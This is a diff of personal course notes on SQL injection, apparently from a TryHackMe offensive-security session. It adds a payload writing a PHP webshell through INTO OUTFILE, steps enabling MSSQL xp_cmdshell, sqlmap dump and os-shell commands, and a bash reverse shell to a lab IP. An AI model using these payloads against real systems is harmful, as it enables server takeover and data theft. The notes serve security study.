@@ -1,3 +1,12 @@
+---
+index: true
+course: "thm"
+chapter: "Offensive security"
+concept: "Session 10"
+---
+
+# Session 10
+
 the suffering is finally over 
 
 MYSQL
@@ -58,6 +67,8 @@ injection structure
 				- table_schema = database() - user created database
 				- group_concat(table_name) - csv output instead of rows
 				- `LIKE %%` - enum
+	- `' UNION SELECT "<?php system($_GET['cmd']);?>", null, null, null, null INTO OUTFILE "/var/www/html/tmp/webshell.php" -- //
+`
 			- common commands
 				- database()
 				- user()
@@ -69,5 +80,31 @@ offsec'                              ← closes the string, like before
 AND IF(1=1, sleep(3), 'false')       ← the conditional probe
 -- //                                ← comment out the rest
 ```
-### Manual and automated code execution
-- 
+### code execution
+- EXECUTE sp_configure 'show advance option', 1; (set show adv option to true)
+- RECONFIGURE (install)
+- EXECUTE sp_configure 'xp_cmdshell', 1; (enable shell)
+- RECONFIGURE 
+- code execution
+	- EXECUTE xp_cmdshell 'command';
+- UNION SELECT 'expression' INTO OUTFILE "path/to/dest" -- //
+	- SELECT ' expression ' (echo resolved expression)
+	- INTO OUTFILE (write to dir)
+### automated attack
+sqlmap
+- sqlmap -u target/exe.php?cmd=1 -p cmd --dump
+	- param (-p)
+	- scan url (-u)
+	- show entire database and credentials found (--dump)
+- setting up shell
+	- burpsuit intercept post request and save into file
+	- run
+		- sqlmap -r post.txt -p item --os-shell --web-root "/var/www/html/tmp"
+### Exercise
+```bash
+bash -i >& /dev/tcp/192.168.45.234/4444 0>&1
+```
+
+note 
+>if the injection site is redirected use the original? (no idea why)
+
